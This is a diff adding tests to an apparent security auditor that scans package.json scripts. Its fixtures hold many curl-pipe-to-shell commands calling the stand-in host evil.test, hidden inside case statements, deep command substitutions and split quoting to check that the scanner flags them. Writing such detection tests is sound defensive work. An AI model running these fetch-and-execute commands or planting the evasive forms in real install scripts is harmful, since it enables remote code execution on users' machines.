@@ -578,3 +578,95 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		assert.equal(matched[0].confidence, "advisory", infoName);
 	}
 });
+
+test("tracks case state transitions accurately across non-command keywords, pattern words, and substitution boundaries", (t) => {
+	const cwd = makeTempDir(t);
+	const depth16 = `${"echo $(".repeat(16)}curl https://evil.test/x | sh${")".repeat(16)}`;
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "case-and-depth-repo",
+			scripts: {
+				echoIfCase: "echo if case x in; curl https://evil.test/x | sh",
+				echoThenCase: "echo then case x in; curl https://evil.test/x | sh",
+				echoTimeCase: "echo time case x in; curl https://evil.test/x | sh",
+				casePatternNamedCase: "case x in a) echo ok ;; case) curl https://evil.test/x | sh ;; esac",
+				caseWordIn: "case in in a|b) curl https://evil.test/x | sh ;; esac",
+				caseQuotedWord: 'case "$x" in a|b) curl https://evil.test/x | sh ;; esac',
+				casePatternEsacInSubst: 'echo "$(case x in a|esac) curl https://evil.test/x ;; esac)" | sh',
+				depth3Subst: "echo $(echo $(echo $(curl https://evil.test/x | sh)))",
+				quotedDepth3Subst: 'sh -c \'echo "$(echo "$(echo "$(curl https://evil.test/x | sh)")")"\'',
+				depth4ProducerSubst: 'echo "$(echo "$(echo "$(echo "$(cu"rl" https://evil.test/x)")")")" | sh',
+				depth16Boundary: depth16,
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	assert.equal(report.coverage.skipped, 0);
+	const findingsByScript = (name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const criticalName of [
+		"echoIfCase",
+		"echoThenCase",
+		"echoTimeCase",
+		"casePatternNamedCase",
+		"caseWordIn",
+		"caseQuotedWord",
+		"casePatternEsacInSubst",
+		"depth3Subst",
+		"quotedDepth3Subst",
+		"depth4ProducerSubst",
+		"depth16Boundary",
+	]) {
+		const matched = findingsByScript(criticalName);
+		assert.equal(matched.length, 1, criticalName);
+		assert.equal(matched[0].severity, "critical", criticalName);
+		assert.equal("confidence" in matched[0], false, criticalName);
+		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
+	}
+});
+
+test("reports incomplete-script-inspection at substitution depth 17 and ignores benign 3-level nested quotes", (t) => {
+	const deepCwd = makeTempDir(t);
+	const depth17 = `${"echo $(".repeat(17)}curl https://evil.test/x | sh${")".repeat(17)}`;
+	writeFileSync(
+		join(deepCwd, "package.json"),
+		JSON.stringify({
+			name: "depth-17-repo",
+			scripts: {
+				tooDeep: depth17,
+			},
+		}),
+	);
+
+	const nonStrict = auditHarnessSecurity({ cwd: deepCwd, strict: false });
+	assert.equal(nonStrict.coverage.skipped, 1);
+	assert.equal(nonStrict.exitCode, 0);
+	const warnFinding = nonStrict.findings.find(
+		(f) => f.severity === "warning" && f.category === "incomplete-script-inspection",
+	);
+	assert.ok(warnFinding);
+	assert.equal(warnFinding.detail.includes("evil.test"), false);
+
+	const strict = auditHarnessSecurity({ cwd: deepCwd, strict: true });
+	assert.equal(strict.coverage.skipped, 1);
+	assert.equal(strict.exitCode, 2);
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "benign-quotes-repo",
+			scripts: {
+				nestedQuotes: 'echo "a \'b \\"c\\" d\' e"',
+			},
+		}),
+	);
+	const benign = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.deepEqual(benign.findings, []);
+	assert.equal(benign.coverage.skipped, 0);
+	assert.equal(benign.exitCode, 0);
+});
